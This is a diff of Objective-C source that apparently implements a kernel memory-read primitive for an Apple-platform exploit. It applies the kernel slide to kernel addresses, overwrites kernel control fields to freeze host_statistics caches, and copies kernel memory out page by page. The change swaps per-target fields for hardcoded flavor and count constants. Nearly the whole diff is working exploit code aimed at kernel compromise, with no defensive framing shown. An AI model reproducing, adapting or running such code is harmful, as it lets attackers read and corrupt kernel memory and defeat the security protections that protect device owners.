@@ -8,6 +8,7 @@
 
 static const uint64_t kBulkPageSize = 0x4000ULL;
 static const NSUInteger kBulkPrimeCalls = 16;
+enum { kBulkFlavor = 3, kBulkCount = 4, kBulkAckFlavor = 5, kBulkAckCount = 12 };
 
 _Static_assert(HOST_VM_INFO64_COUNT == 0x68, "24B156 HOST_VM_INFO64 count changed");
 
@@ -83,18 +84,18 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     uint64_t ackControl = 0;
     uint64_t ackOriginalData = 0;
     uint64_t primaryPointerField = 0;
-    const size_t windowSize = (size_t)_target.bulkReadCount * sizeof(uint32_t);
-    const size_t ackWindowSize = (size_t)_target.bulkReadAckCount * sizeof(uint32_t);
-    if (windowSize != 16 || ackWindowSize < sizeof(uint64_t) || ackWindowSize > kBulkPageSize || __builtin_add_overflow(_target.bulkReadControlBase, self.slide, &control) ||
-        __builtin_add_overflow(_target.bulkReadDataBase, self.slide, &originalData) || __builtin_add_overflow(_target.bulkReadAckControlBase, self.slide, &ackControl) ||
-        __builtin_add_overflow(_target.bulkReadAckDataBase, self.slide, &ackOriginalData) || __builtin_add_overflow(control, 0x18ULL, &primaryPointerField)) {
+    const size_t windowSize = (size_t)kBulkCount * sizeof(uint32_t);
+    const size_t ackWindowSize = (size_t)kBulkAckCount * sizeof(uint32_t);
+    if (windowSize != 16 || ackWindowSize < sizeof(uint64_t) || ackWindowSize > kBulkPageSize || __builtin_add_overflow(_layout.bulkReadControlBase, self.slide, &control) ||
+        __builtin_add_overflow(_layout.bulkReadDataBase, self.slide, &originalData) || __builtin_add_overflow(_layout.bulkReadAckControlBase, self.slide, &ackControl) ||
+        __builtin_add_overflow(_layout.bulkReadAckDataBase, self.slide, &ackOriginalData) || __builtin_add_overflow(control, 0x18ULL, &primaryPointerField)) {
         return [self fail:@"bulk cache address invariant failed" code:84 error:error];
     }
-    NSData* prime = BulkHostStatisticsCacheCopy(_target.bulkReadFlavor, _target.bulkReadCount, kBulkPrimeCalls);
+    NSData* prime = BulkHostStatisticsCacheCopy(kBulkFlavor, kBulkCount, kBulkPrimeCalls);
     if (!prime || prime.length != windowSize) {
         return [self fail:@"bulk primary-cache prime failed" code:84 error:error];
     }
-    NSData* ackPrime = BulkHostStatisticsCacheCopy(_target.bulkReadAckFlavor, _target.bulkReadAckCount, kBulkPrimeCalls);
+    NSData* ackPrime = BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, kBulkPrimeCalls);
     if (!ackPrime || ackPrime.length != ackWindowSize) {
         return [self fail:@"bulk acknowledgement-cache prime failed" code:84 error:error];
     }
@@ -115,7 +116,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     NSError* ackError = nil;
     BOOL freezeAckLast = [self write64MaxAtAddress:ackControl value:UINT64_MAX error:&ackError];
     BOOL freezeAckCurrent = freezeAckLast && [self write64MaxAtAddress:ackControl + 8 value:0x100 error:&ackError];
-    NSData* ackFrozen = freezeAckCurrent ? BulkHostStatisticsCacheCopy(_target.bulkReadAckFlavor, _target.bulkReadAckCount, 1) : nil;
+    NSData* ackFrozen = freezeAckCurrent ? BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, 1) : nil;
     if (!ackFrozen || ackFrozen.length != ackWindowSize) {
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk acknowledgement-cache freeze failed" code:84 error:error];
@@ -154,7 +155,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk primary-cache freeze failed" code:84 error:error];
     }
-    NSData* frozen = BulkHostStatisticsCacheCopy(_target.bulkReadFlavor, _target.bulkReadCount, 1);
+    NSData* frozen = BulkHostStatisticsCacheCopy(kBulkFlavor, kBulkCount, 1);
     if (!frozen || frozen.length != windowSize) {
         [self endBulkReadSessionWithError:nil];
         return [self fail:@"bulk primary-cache verification failed" code:84 error:error];
@@ -165,10 +166,10 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
 }
 
 - (BOOL)copyBulkReadAcknowledgedPointer:(uint64_t*)value error:(NSError**)error {
-    if (!_bulk.active || _bulk.ackControl == 0 || _target.bulkReadAckFlavor == 0 || _target.bulkReadAckCount == 0) {
+    if (!_bulk.active || _bulk.ackControl == 0 || kBulkAckFlavor == 0 || kBulkAckCount == 0) {
         return [self fail:@"bulk acknowledgement requested without a cache" code:85 error:error];
     }
-    NSData* snapshot = BulkHostStatisticsCacheCopy(_target.bulkReadAckFlavor, _target.bulkReadAckCount, 1);
+    NSData* snapshot = BulkHostStatisticsCacheCopy(kBulkAckFlavor, kBulkAckCount, 1);
     if (!snapshot || snapshot.length < sizeof(uint64_t)) {
         return [self fail:@"bulk acknowledgement copy failed" code:85 error:error];
     }
@@ -249,7 +250,7 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     uint64_t cursor = address;
     size_t remaining = size;
     const uint64_t pageMask = kBulkPageSize - 1;
-    const size_t windowSize = (size_t)_target.bulkReadCount * sizeof(uint32_t);
+    const size_t windowSize = (size_t)kBulkCount * sizeof(uint32_t);
     while (remaining != 0) {
         uint64_t pageOffset = cursor & pageMask;
         size_t pageRemaining = (size_t)(kBulkPageSize - pageOffset);
@@ -266,8 +267,8 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
         }
         uint32_t words[HOST_VM_INFO64_COUNT] = {0};
         mach_msg_type_number_t hostCount = 0;
-        kern_return_t hostReturn = BulkHostStatisticsFill(_target.bulkReadFlavor, _target.bulkReadCount, 1, words, &hostCount);
-        if (hostReturn != KERN_SUCCESS || hostCount != _target.bulkReadCount) {
+        kern_return_t hostReturn = BulkHostStatisticsFill(kBulkFlavor, kBulkCount, 1, words, &hostCount);
+        if (hostReturn != KERN_SUCCESS || hostCount != kBulkCount) {
             return [self fail:[NSString stringWithFormat:@"bulk copyout %@ failed kr=0x%x count=%u", KRWHex64(windowStart), hostReturn, hostCount] code:85 error:error];
         }
         memcpy(destination, (const uint8_t*)words + sourceOffset, amount);
@@ -349,9 +350,9 @@ static NSData* BulkHostStatisticsCacheCopy(host_flavor_t flavor, mach_msg_type_n
     if (!ackRestored) {
         return [self fail:[NSString stringWithFormat:@"bulk acknowledgement-pointer restore failed: %@", restoreError.localizedDescription ?: @"unknown"] code:86 error:error];
     }
-    if (![self rearmBulkControl:_bulk.ackControl flavor:_target.bulkReadAckFlavor count:_target.bulkReadAckCount error:error] || ![self rearmBulkControl:_bulk.control
-                                                                                                                                                  flavor:_target.bulkReadFlavor
-                                                                                                                                                   count:_target.bulkReadCount
+    if (![self rearmBulkControl:_bulk.ackControl flavor:kBulkAckFlavor count:kBulkAckCount error:error] || ![self rearmBulkControl:_bulk.control
+                                                                                                                                                  flavor:kBulkFlavor
+                                                                                                                                                   count:kBulkCount
                                                                                                                                                    error:error])
         return NO;
     memset(&_bulk, 0, sizeof(_bulk));
